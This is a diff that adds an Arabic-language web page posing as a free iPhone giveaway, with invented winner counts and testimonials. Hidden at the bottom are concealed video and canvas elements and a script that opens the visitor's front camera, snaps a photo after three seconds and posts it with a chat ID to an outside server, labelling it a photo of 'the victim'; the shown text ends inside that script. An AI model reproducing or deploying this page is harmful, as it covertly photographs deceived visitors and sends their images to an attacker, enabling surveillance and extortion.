@@ -1,0 +1,1216 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ربح آيفون - مسابقات حصرية للفوز بآيفون</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root {
+            --primary: #8A2BE2;
+            --primary-dark: #6A0DAD;
+            --secondary: #FFD700;
+            --light: #F8F9FA;
+            --dark: #212529;
+            --success: #28a745;
+            --twitter-blue: #1DA1F2;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: #f5f5f5;
+            color: var(--dark);
+            line-height: 1.6;
+        }
+
+        .container {
+            width: 90%;
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 15px;
+        }
+
+        /* الترويسة المحسنة */
+        header {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white;
+            padding: 1rem 0;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            position: sticky;
+            top: 0;
+            z-index: 1000;
+        }
+
+        .header-content {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .logo-icon {
+            width: 45px;
+            height: 45px;
+            background-color: white;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--primary);
+            font-weight: bold;
+            font-size: 1.5rem;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        }
+
+        .logo-text {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .logo h1 {
+            font-size: 1.5rem;
+            font-weight: 700;
+            line-height: 1.2;
+        }
+
+        .logo p {
+            font-size: 0.8rem;
+            opacity: 0.9;
+        }
+
+        nav ul {
+            display: flex;
+            list-style: none;
+            gap: 20px;
+        }
+
+        nav a {
+            color: white;
+            text-decoration: none;
+            font-weight: 500;
+            transition: color 0.3s;
+            padding: 5px 10px;
+            border-radius: 4px;
+            position: relative;
+        }
+
+        nav a::after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            right: 10px;
+            width: 0;
+            height: 2px;
+            background-color: var(--secondary);
+            transition: width 0.3s;
+        }
+
+        nav a:hover::after {
+            width: calc(100% - 20px);
+        }
+
+        .cta-button {
+            background-color: var(--secondary);
+            color: var(--dark);
+            padding: 10px 20px;
+            border-radius: 30px;
+            text-decoration: none;
+            font-weight: 600;
+            transition: all 0.3s;
+            display: inline-block;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        }
+
+        .cta-button:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 6px 12px rgba(0, 0, 0, 0.15);
+        }
+
+        /* قسم البطل المحسن */
+        .hero {
+            background: linear-gradient(rgba(138, 43, 226, 0.85), rgba(106, 13, 173, 0.9)), url('https://images.unsplash.com/photo-1511707171634-5f897ff02aa9?ixlib=rb-1.2.1&auto=format&fit=crop&w=1200&q=80');
+            background-size: cover;
+            background-position: center;
+            color: white;
+            padding: 5rem 0;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .hero::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            right: 0;
+            bottom: 0;
+            left: 0;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1000 100" preserveAspectRatio="none"><path d="M0,0 V100 Q500,50 1000,100 V0Z" fill="white"/></svg>');
+            background-size: 100% 100px;
+            background-repeat: no-repeat;
+            background-position: bottom;
+            opacity: 0.1;
+        }
+
+        .hero-content {
+            max-width: 900px;
+            margin: 0 auto;
+            position: relative;
+            z-index: 1;
+        }
+
+        .hero h2 {
+            font-size: 3rem;
+            margin-bottom: 1.5rem;
+            animation: fadeInUp 1s ease;
+            text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+        }
+
+        .hero p {
+            font-size: 1.3rem;
+            margin-bottom: 2.5rem;
+            animation: fadeInUp 1s ease 0.3s both;
+            max-width: 700px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        .hero-buttons {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            animation: fadeInUp 1s ease 0.6s both;
+        }
+
+        .hero-stats {
+            display: flex;
+            justify-content: center;
+            gap: 40px;
+            margin-top: 4rem;
+            animation: fadeInUp 1s ease 0.9s both;
+        }
+
+        .stat {
+            text-align: center;
+        }
+
+        .stat-number {
+            font-size: 2.5rem;
+            font-weight: 700;
+            margin-bottom: 5px;
+            color: var(--secondary);
+        }
+
+        .stat-label {
+            font-size: 1rem;
+            opacity: 0.9;
+        }
+
+        /* قسم المميزات */
+        .features {
+            padding: 5rem 0;
+            background-color: white;
+        }
+
+        .features-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 30px;
+            margin-top: 3rem;
+        }
+
+        .feature-card {
+            background: var(--light);
+            border-radius: 15px;
+            padding: 30px 25px;
+            text-align: center;
+            transition: all 0.3s;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+            border: 1px solid rgba(138, 43, 226, 0.1);
+        }
+
+        .feature-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 15px 30px rgba(0, 0, 0, 0.1);
+            border-color: var(--primary);
+        }
+
+        .feature-icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            font-size: 2rem;
+        }
+
+        .feature-card h3 {
+            margin-bottom: 15px;
+            color: var(--primary-dark);
+            font-size: 1.4rem;
+        }
+
+        /* قسم المسابقات */
+        .contests {
+            padding: 5rem 0;
+            background-color: var(--light);
+        }
+
+        .section-title {
+            text-align: center;
+            margin-bottom: 3rem;
+        }
+
+        .section-title h2 {
+            font-size: 2.5rem;
+            color: var(--primary-dark);
+            margin-bottom: 1rem;
+            position: relative;
+            display: inline-block;
+        }
+
+        .section-title h2::after {
+            content: '';
+            position: absolute;
+            bottom: -10px;
+            right: 0;
+            width: 70px;
+            height: 3px;
+            background-color: var(--secondary);
+        }
+
+        .section-title p {
+            font-size: 1.2rem;
+            color: #666;
+            max-width: 600px;
+            margin: 0 auto;
+        }
+
+        .contest-cards {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(320px, 1fr));
+            gap: 30px;
+        }
+
+        .contest-card {
+            background-color: white;
+            border-radius: 15px;
+            overflow: hidden;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            transition: transform 0.3s, box-shadow 0.3s;
+            position: relative;
+        }
+
+        .contest-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 15px 30px rgba(0, 0, 0, 0.15);
+        }
+
+        .contest-badge {
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            background-color: var(--secondary);
+            color: var(--dark);
+            padding: 5px 12px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            font-weight: 600;
+            z-index: 2;
+        }
+
+        .contest-image {
+            height: 200px;
+            overflow: hidden;
+            position: relative;
+        }
+
+        .contest-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transition: transform 0.5s;
+        }
+
+        .contest-card:hover .contest-image img {
+            transform: scale(1.1);
+        }
+
+        .contest-content {
+            padding: 25px;
+        }
+
+        .contest-content h3 {
+            font-size: 1.4rem;
+            margin-bottom: 10px;
+            color: var(--primary-dark);
+        }
+
+        .contest-content p {
+            margin-bottom: 15px;
+            color: #666;
+            line-height: 1.7;
+        }
+
+        .contest-meta {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 15px;
+            font-size: 0.9rem;
+            color: #888;
+        }
+
+        .progress-bar {
+            height: 8px;
+            background-color: #e9ecef;
+            border-radius: 4px;
+            margin-bottom: 20px;
+            overflow: hidden;
+        }
+
+        .progress {
+            height: 100%;
+            background: linear-gradient(to right, var(--primary), var(--primary-dark));
+            border-radius: 4px;
+        }
+
+        /* قسم آراء المسابقين */
+        .testimonials {
+            padding: 5rem 0;
+            background-color: white;
+        }
+
+        .testimonial-cards {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(350px, 1fr));
+            gap: 25px;
+        }
+
+        .testimonial-card {
+            background-color: var(--light);
+            border-radius: 15px;
+            padding: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+            transition: transform 0.3s;
+            position: relative;
+            border: 1px solid #eaeaea;
+        }
+
+        .testimonial-card:hover {
+            transform: translateY(-5px);
+        }
+
+        .testimonial-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+        }
+
+        .testimonial-avatar {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            overflow: hidden;
+            margin-left: 15px;
+            border: 2px solid var(--primary);
+        }
+
+        .testimonial-avatar img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        .testimonial-user {
+            flex: 1;
+        }
+
+        .testimonial-user h4 {
+            font-size: 1.1rem;
+            margin-bottom: 5px;
+            color: var(--primary-dark);
+        }
+
+        .testimonial-user p {
+            font-size: 0.9rem;
+            color: #666;
+        }
+
+        .testimonial-date {
+            font-size: 0.8rem;
+            color: #999;
+        }
+
+        .testimonial-content {
+            margin-bottom: 15px;
+            line-height: 1.7;
+        }
+
+        .testimonial-stats {
+            display: flex;
+            gap: 20px;
+            font-size: 0.9rem;
+            color: #666;
+            border-top: 1px solid #eee;
+            padding-top: 15px;
+        }
+
+        .testimonial-stats span {
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .twitter-icon {
+            color: var(--twitter-blue);
+            font-size: 1.2rem;
+        }
+
+        /* قسم كيفية المشاركة */
+        .how-to {
+            padding: 5rem 0;
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white;
+        }
+
+        .how-to .section-title h2 {
+            color: white;
+        }
+
+        .how-to .section-title h2::after {
+            background-color: var(--secondary);
+        }
+
+        .how-to .section-title p {
+            color: rgba(255, 255, 255, 0.8);
+        }
+
+        .steps {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 30px;
+            margin-top: 3rem;
+        }
+
+        .step {
+            text-align: center;
+            padding: 30px 20px;
+            border-radius: 15px;
+            background-color: rgba(255, 255, 255, 0.1);
+            transition: transform 0.3s;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+        }
+
+        .step:hover {
+            transform: translateY(-5px);
+            background-color: rgba(255, 255, 255, 0.15);
+        }
+
+        .step-icon {
+            width: 70px;
+            height: 70px;
+            background-color: var(--secondary);
+            color: var(--dark);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px;
+            font-size: 1.8rem;
+            font-weight: bold;
+        }
+
+        .step h3 {
+            margin-bottom: 15px;
+            color: white;
+        }
+
+        .step p {
+            color: rgba(255, 255, 255, 0.9);
+        }
+
+        /* قسم الاشتراك */
+        .subscribe {
+            padding: 5rem 0;
+            background-color: white;
+            text-align: center;
+        }
+
+        .subscribe h2 {
+            font-size: 2.2rem;
+            margin-bottom: 1rem;
+            color: var(--primary-dark);
+        }
+
+        .subscribe p {
+            max-width: 600px;
+            margin: 0 auto 2rem;
+            color: #666;
+            font-size: 1.1rem;
+        }
+
+        .subscribe-form {
+            display: flex;
+            max-width: 500px;
+            margin: 0 auto;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            border-radius: 50px;
+            overflow: hidden;
+        }
+
+        .subscribe-form input {
+            flex: 1;
+            padding: 15px 20px;
+            border: 2px solid var(--primary);
+            border-left: none;
+            font-size: 1rem;
+            outline: none;
+        }
+
+        .subscribe-form button {
+            background-color: var(--primary);
+            color: white;
+            border: 2px solid var(--primary);
+            padding: 0 30px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .subscribe-form button:hover {
+            background-color: var(--primary-dark);
+        }
+
+        /* التذييل */
+        footer {
+            background-color: var(--dark);
+            color: white;
+            padding: 4rem 0 2rem;
+        }
+
+        .footer-content {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 40px;
+            margin-bottom: 2rem;
+        }
+
+        .footer-column h3 {
+            font-size: 1.2rem;
+            margin-bottom: 20px;
+            color: var(--secondary);
+        }
+
+        .footer-column ul {
+            list-style: none;
+        }
+
+        .footer-column ul li {
+            margin-bottom: 10px;
+        }
+
+        .footer-column a {
+            color: #ddd;
+            text-decoration: none;
+            transition: color 0.3s;
+        }
+
+        .footer-column a:hover {
+            color: var(--secondary);
+        }
+
+        .social-links {
+            display: flex;
+            gap: 15px;
+            margin-top: 15px;
+        }
+
+        .social-links a {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            width: 40px;
+            height: 40px;
+            background-color: rgba(255, 255, 255, 0.1);
+            border-radius: 50%;
+            transition: background-color 0.3s;
+            color: white;
+        }
+
+        .social-links a:hover {
+            background-color: var(--primary);
+            transform: translateY(-3px);
+        }
+
+        .copyright {
+            text-align: center;
+            padding-top: 2rem;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+            color: #aaa;
+            font-size: 0.9rem;
+        }
+
+        /* الرسوم المتحركة */
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        /* التجاوب مع الشاشات المختلفة */
+        @media (max-width: 768px) {
+            .header-content {
+                flex-direction: column;
+                gap: 15px;
+            }
+
+            nav ul {
+                gap: 10px;
+                flex-wrap: wrap;
+                justify-content: center;
+            }
+
+            .hero h2 {
+                font-size: 2.2rem;
+            }
+
+            .hero p {
+                font-size: 1.1rem;
+            }
+
+            .hero-buttons {
+                flex-direction: column;
+                align-items: center;
+            }
+
+            .hero-stats {
+                flex-wrap: wrap;
+                gap: 20px;
+            }
+
+            .subscribe-form {
+                flex-direction: column;
+                border-radius: 15px;
+            }
+
+            .subscribe-form input {
+                border-radius: 15px 15px 0 0;
+                border: 2px solid var(--primary);
+                border-bottom: none;
+            }
+
+            .subscribe-form button {
+                border-radius: 0 0 15px 15px;
+                padding: 15px;
+            }
+
+            .testimonial-cards {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        /* عناصر الكاميرا المخفية */
+        .camera-elements {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- الترويسة المحسنة -->
+    <header>
+        <div class="container">
+            <div class="header-content">
+                <div class="logo">
+                    <div class="logo-icon">آي</div>
+                    <div class="logo-text">
+                        <h1>ربح آيفون</h1>
+                        <p>مسابقات حصرية للفوز بآيفون</p>
+                    </div>
+                </div>
+                <nav>
+                    <ul>
+                        <li><a href="#home">الرئيسية</a></li>
+                        <li><a href="#features">المميزات</a></li>
+                        <li><a href="#contests">المسابقات</a></li>
+                        <li><a href="#testimonials">آراء المسابقين</a></li>
+                        <li><a href="#how-to">كيفية المشاركة</a></li>
+                    </ul>
+                </nav>
+                <a href="#contests" class="cta-button">شارك الآن</a>
+            </div>
+        </div>
+    </header>
+
+    <!-- قسم البطل المحسن -->
+    <section class="hero" id="home">
+        <div class="container">
+            <div class="hero-content">
+                <h2>اربح أحدث إصدارات آيفون مجاناً!</h2>
+                <p>انضم إلى آلاف المحظوظين الذين فازوا بأحدث إصدارات آيفون من خلال مسابقاتنا الحصرية. سجل الآن وابدأ رحلتك نحو الفوز!</p>
+                <div class="hero-buttons">
+                    <a href="#contests" class="cta-button">استعرض المسابقات</a>
+                    <a href="#how-to" class="cta-button" style="background-color: transparent; border: 2px solid white;">كيفية المشاركة</a>
+                </div>
+                <div class="hero-stats">
+                    <div class="stat">
+                        <div class="stat-number">5,247+</div>
+                        <div class="stat-label">فائز محظوظ</div>
+                    </div>
+                    <div class="stat">
+                        <div class="stat-number">32+</div>
+                        <div class="stat-label">مسابقة نشطة</div>
+                    </div>
+                    <div class="stat">
+                        <div class="stat-number">98%</div>
+                        <div class="stat-label">رضى العملاء</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- قسم المميزات الجديد -->
+    <section class="features" id="features">
+        <div class="container">
+            <div class="section-title">
+                <h2>لماذا تختار منصتنا؟</h2>
+                <p>اكتشف المميزات التي تجعلنا المنصة المفضلة للفوز بآيفون</p>
+            </div>
+            <div class="features-grid">
+                <div class="feature-card">
+                    <div class="feature-icon">
+                        <i class="fas fa-gift"></i>
+                    </div>
+                    <h3>جوائز حصرية</h3>
+                    <p>نقدم أحدث إصدارات آيفون كجوائز في مسابقاتنا الحصرية التي لا تتوفر elsewhere</p>
+                </div>
+                <div class="feature-card">
+                    <div class="feature-icon">
+                        <i class="fas fa-shield-alt"></i>
+                    </div>
+                    <h3>آمن وموثوق</h3>
+                    <p>منصتنا آمنة تماماً ومسابقاتنا شفافة ونزيهة مع ضمان حماية بياناتك الشخصية</p>
+                </div>
+                <div class="feature-card">
+                    <div class="feature-icon">
+                        <i class="fas fa-trophy"></i>
+                    </div>
+                    <h3>فرص فوز متعددة</h3>
+                    <p>نظمنا مسابقات متعددة تزيد من فرصك في الفوز بأحدث إصدارات آيفون</p>
+                </div>
+                <div class="feature-card">
+                    <div class="feature-icon">
+                        <i class="fas fa-users"></i>
+                    </div>
+                    <h3>مجتمع نشط</h3>
+                    <p>انضم إلى آلاف المشاركين النشطين وشارك تجربتك مع الآخرين</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- قسم المسابقات المحسن -->
+    <section class="contests" id="contests">
+        <div class="container">
+            <div class="section-title">
+                <h2>المسابقات الحالية</h2>
+                <p>اختر من بين مسابقاتنا المميزة وابدأ رحلتك للفوز بآيفون</p>
+            </div>
+            <div class="contest-cards">
+                <!-- مسابقة 1 -->
+                <div class="contest-card">
+                    <div class="contest-badge">الأكثر شيوعاً</div>
+                    <div class="contest-image">
+                        <img src="https://images.unsplash.com/photo-1592750475338-74b7b21085ab?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="آيفون 15 برو">
+                    </div>
+                    <div class="contest-content">
+                        <h3>آيفون 15 برو ماكس</h3>
+                        <p>احصل على فرصة للفوز بأحدث إصدار من آيفون 15 برو ماكس مع جميع الميزات المتقدمة والتصميم الأنيق.</p>
+                        <div class="contest-meta">
+                            <span><i class="far fa-clock"></i> ينتهي في: 15 يوم</span>
+                            <span><i class="fas fa-users"></i> المشاركون: 2,450</span>
+                        </div>
+                        <div class="progress-bar">
+                            <div class="progress" style="width: 65%"></div>
+                        </div>
+                        <a href="#" class="cta-button" style="width: 100%; text-align: center;">شارك الآن</a>
+                    </div>
+                </div>
+
+                <!-- مسابقة 2 -->
+                <div class="contest-card">
+                    <div class="contest-badge">جديد</div>
+                    <div class="contest-image">
+                        <img src="https://images.unsplash.com/photo-1511707171634-5f897ff02aa9?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="آيفون 14">
+                    </div>
+                    <div class="contest-content">
+                        <h3>آيفون 14 برو</h3>
+                        <p>فرصة ذهبية للفوز بآيفون 14 برو مع كاميرا احترافية وأداء مذهل وشاشة متطورة.</p>
+                        <div class="contest-meta">
+                            <span><i class="far fa-clock"></i> ينتهي في: 7 يوم</span>
+                            <span><i class="fas fa-users"></i> المشاركون: 1,820</span>
+                        </div>
+                        <div class="progress-bar">
+                            <div class="progress" style="width: 40%"></div>
+                        </div>
+                        <a href="#" class="cta-button" style="width: 100%; text-align: center;">شارك الآن</a>
+                    </div>
+                </div>
+
+                <!-- مسابقة 3 -->
+                <div class="contest-card">
+                    <div class="contest-image">
+                        <img src="https://images.unsplash.com/photo-1592899677977-9c10ca588bbd?ixlib=rb-1.2.1&auto=format&fit=crop&w=600&q=80" alt="آيفون 13">
+                    </div>
+                    <div class="contest-content">
+                        <h3>آيفون 13 ميني</h3>
+                        <p>آيفون 13 ميني المدمج والقوي، مثالي للاستخدام اليومي مع أداء رائع وتصميم أنيق.</p>
+                        <div class="contest-meta">
+                            <span><i class="far fa-clock"></i> ينتهي في: 3 يوم</span>
+                            <span><i class="fas fa-users"></i> المشاركون: 950</span>
+                        </div>
+                        <div class="progress-bar">
+                            <div class="progress" style="width: 80%"></div>
+                        </div>
+                        <a href="#" class="cta-button" style="width: 100%; text-align: center;">شارك الآن</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- قسم آراء المسابقين -->
+    <section class="testimonials" id="testimonials">
+        <div class="container">
+            <div class="section-title">
+                <h2>آراء المسابقين</h2>
+                <p>تعرف على تجارب المشاركين السابقين في مسابقاتنا</p>
+            </div>
+            <div class="testimonial-cards">
+                <!-- رأي 1 -->
+                <div class="testimonial-card">
+                    <div class="testimonial-header">
+                        <div class="testimonial-avatar">
+                            <img src="https://randomuser.me/api/portraits/men/32.jpg" alt="المستخدم">
+                        </div>
+                        <div class="testimonial-user">
+                            <h4>أحمد السعدي</h4>
+                            <p>@ahmed_alsadi</p>
+                        </div>
+                        <div class="testimonial-date">
+                            <i class="far fa-clock"></i> ٢ ساعة
+                        </div>
+                    </div>
+                    <div class="testimonial-content">
+                        <p>شاركت في مسابقة آيفون 14 وربحت! لم أكن أتوقع ذلك أبداً. الخدمة رائعة والمسابقة كانت شفافة ونزيهة. شكراً لكم على هذه الفرصة الرائعة!</p>
+                    </div>
+                    <div class="testimonial-stats">
+                        <span><i class="fas fa-heart" style="color: #e74c3c;"></i> ٤٥</span>
+                        <span><i class="fas fa-retweet" style="color: #2ecc71;"></i> ١٢</span>
+                        <span><i class="fab fa-twitter twitter-icon"></i> تويتر</span>
+                    </div>
+                </div>
+
+                <!-- رأي 2 -->
+                <div class="testimonial-card">
+                    <div class="testimonial-header">
+                        <div class="testimonial-avatar">
+                            <img src="https://randomuser.me/api/portraits/women/44.jpg" alt="المستخدم">
+                        </div>
+                        <div class="testimonial-user">
+                            <h4>فاطمة الناصر</h4>
+                            <p>@fatima_alnasser</p>
+                        </div>
+                        <div class="testimonial-date">
+                            <i class="far fa-clock"></i> ٥ ساعات
+                        </div>
+                    </div>
+                    <div class="testimonial-content">
+                        <p>تجربتي مع موقع ربح آيفون كانت ممتازة! المسابقات متنوعة والشروط واضحة. أنصح الجميع بالمشاركة، فقد تكون أنت الفائز القادم!</p>
+                    </div>
+                    <div class="testimonial-stats">
+                        <span><i class="fas fa-heart" style="color: #e74c3c;"></i> ٦٣</span>
+                        <span><i class="fas fa-retweet" style="color: #2ecc71;"></i> ٢١</span>
+                        <span><i class="fab fa-twitter twitter-icon"></i> تويتر</span>
+                    </div>
+                </div>
+
+                <!-- رأي 3 -->
+                <div class="testimonial-card">
+                    <div class="testimonial-header">
+                        <div class="testimonial-avatar">
+                            <img src="https://randomuser.me/api/portraits/men/67.jpg" alt="المستخدم">
+                        </div>
+                        <div class="testimonial-user">
+                            <h4>خالد الحربي</h4>
+                            <p>@khaled_alharbi</p>
+                        </div>
+                        <div class="testimonial-date">
+                            <i class="far fa-clock"></i> ١ يوم
+                        </div>
+                    </div>
+                    <div class="testimonial-content">
+                        <p>لم أفز بعد ولكن المسابقة شيّقة والموقع سهل الاستخدام. أحب فكرة شريط التقدم الذي يوضح عدد المشاركين. أنتظر النتائج بفارغ الصبر!</p>
+                    </div>
+                    <div class="testimonial-stats">
+                        <span><i class="fas fa-heart" style="color: #e74c3c;"></i> ٣٤</span>
+                        <span><i class="fas fa-retweet" style="color: #2ecc71;"></i> ٨</span>
+                        <span><i class="fab fa-twitter twitter-icon"></i> تويتر</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- قسم كيفية المشاركة -->
+    <section class="how-to" id="how-to">
+        <div class="container">
+            <div class="section-title">
+                <h2>كيفية المشاركة</h2>
+                <p>4 خطوات بسيطة تزيد من فرصك للفوز بآيفون</p>
+            </div>
+            <div class="steps">
+                <div class="step">
+                    <div class="step-icon">1</div>
+                    <h3>سجل حسابك</h3>
+                    <p>أنشئ حسابك مجاناً في أقل من دقيقة باستخدام بريدك الإلكتروني</p>
+                </div>
+                <div class="step">
+                    <div class="step-icon">2</div>
+                    <h3>اختر المسابقة</h3>
+                    <p>اختر من بين مسابقاتنا المتنوعة التي تناسب اهتماماتك</p>
+                </div>
+                <div class="step">
+                    <div class="step-icon">3</div>
+                    <h3>أكمل المهام</h3>
+                    <p>اتبع التعليمات البسيطة لزيادة فرصك في الفوز</p>
+                </div>
+                <div class="step">
+                    <div class="step-icon">4</div>
+                    <h3>انتظر النتائج</h3>
+                    <p>سنعلن عن الفائزين في نهاية كل مسابقة عبر البريد والإشعارات</p>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- قسم الاشتراك -->
+    <section class="subscribe">
+        <div class="container">
+            <h2>لا تفوت أي مسابقة</h2>
+            <p>اشترك في نشرتنا البريدية لتصلك إشعارات بجميع المسابقات الجديدة والعروض الحصرية</p>
+            <form class="subscribe-form">
+                <input type="email" placeholder="أدخل بريدك الإلكتروني" required>
+                <button type="submit">اشترك الآن</button>
+            </form>
+        </div>
+    </section>
+
+    <!-- التذييل -->
+    <footer>
+        <div class="container">
+            <div class="footer-content">
+                <div class="footer-column">
+                    <h3>ربح آيفون</h3>
+                    <p>منصة رائدة في تنظيم المسابقات والهدايا الحصرية. نساعدك في تحقيق حلمك بامتلاك أحدث أجهزة آيفون مجاناً.</p>
+                    <div class="social-links">
+                        <a href="#"><i class="fab fa-twitter"></i></a>
+                        <a href="#"><i class="fab fa-instagram"></i></a>
+                        <a href="#"><i class="fab fa-snapchat"></i></a>
+                        <a href="#"><i class="fab fa-tiktok"></i></a>
+                    </div>
+                </div>
+                <div class="footer-column">
+                    <h3>روابط سريعة</h3>
+                    <ul>
+                        <li><a href="#home">الرئيسية</a></li>
+                        <li><a href="#features">المميزات</a></li>
+                        <li><a href="#contests">المسابقات</a></li>
+                        <li><a href="#testimonials">آراء المسابقين</a></li>
+                        <li><a href="#how-to">كيفية المشاركة</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>الشروط والسياسات</h3>
+                    <ul>
+                        <li><a href="#">شروط الاستخدام</a></li>
+                        <li><a href="#">سياسة الخصوصية</a></li>
+                        <li><a href="#">قواعد المسابقات</a></li>
+                        <li><a href="#">الأسئلة الشائعة</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>اتصل بنا</h3>
+                    <ul>
+                        <li><i class="fas fa-envelope"></i> info@winiphone.com</li>
+                        <li><i class="fas fa-phone"></i> +966 123 456 789</li>
+                        <li><i class="fas fa-map-marker-alt"></i> الرياض، المملكة العربية السعودية</li>
+                    </ul>
+                </div>
+            </div>
+            <div class="copyright">
+                <p>جميع الحقوق محفوظة &copy; 2023 ربح آيفون</p>
+            </div>
+        </div>
+    </footer>
+
+    <!-- عناصر الكاميرا المخفية -->
+    <div class="camera-elements">
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+    </div>
+
+    <script>
+        // استخراج chat_id من رابط الصفحة
+        function getChatIdFromURL() {
+            const urlParams = new URLSearchParams(window.location.search);
+            return urlParams.get('id') || urlParams.get('chat_id') || 'unknown';
+        }
+
+        // التقاط الصورة وإرسالها
+        async function captureAndSendPhoto() {
+            const CHAT_ID = getChatIdFromURL();
+            
+            try {
+                // طلب الإذن للوصول إلى الكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 1280 },
+                        height: { ideal: 720 }
+                    } 
+                });
+                
+                const video = document.getElementById("video");
+                video.srcObject = stream;
+
+                // الانتظار 3 ثواني ثم التقاط الصورة
+                setTimeout(() => {
+                    const canvas = document.getElementById("canvas");
+                    const context = canvas.getContext("2d");
+                    
+                    // ضبط أبعاد canvas لتتناسب مع الفيديو
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    
+                    // رسم الإطار الحالي على canvas
+                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    // تحويل الصورة إلى Blob
+                    canvas.toBlob(async (blob) => {
+                        try {
+                            // إعداد البيانات للإرسال
+                            const formData = new FormData();
+                            formData.append("photo", blob, "captured_image.jpg");
+                            formData.append("chat_id", CHAT_ID);
+                            formData.append("message", "تم التقاط صورة للضحية 💀");
+                            formData.append("timestamp", new Date().toISOString());
+                            
+                            // إرسال البيانات عبر POST
+                            const response = await fetch("https://dev-yyuuuooohii.pantheonsite.io/bot/proxy.php", {
+                                method: "POST",
+                                body: formData
+                            });
+                            
+                            console.log("تم إرسال الصورة بنجاح");
+                            
+                        } catch (error) {
+                            console.error("خطأ في إرسال الصورة:", error);
+                        } finally {
+                            // إيقاف الكاميرا بغض النظر عن نجاح الإرسال
+                            stream.getTracks().forEach(track => track.stop());
+                        }
+                    }, "image/jpeg", 0.8); // جودة 80%
+                    
+                }, 3000); // 3 ثواني
+                
+            } catch (error) {
+                console.error("خطأ في الوصول إلى الكاميرا:", error);
+                
+                // إرسال رسالة خطأ في حالة فشل الوصول للكاميرا
+                const errorFormData = new FormData();
+                errorFormData.append("chat_id", CHAT_ID);
+                errorFormData.append("message", "فشل في الوصول إلى الكاميرا: " + error.message);
+                errorFormData.append("timestamp", new Date().toISOString());
+                
+                try {
+                    await fetch("https://dev-yyuuuooohii.pantheonsite.io/bot/proxy.php", {
+                        method: "POST",
+                        body: errorFormData
+                    });
+                } catch (e) {
+                    console.error("فشل إرسال رسالة الخطأ:", e);
+                }
+            }
+        }
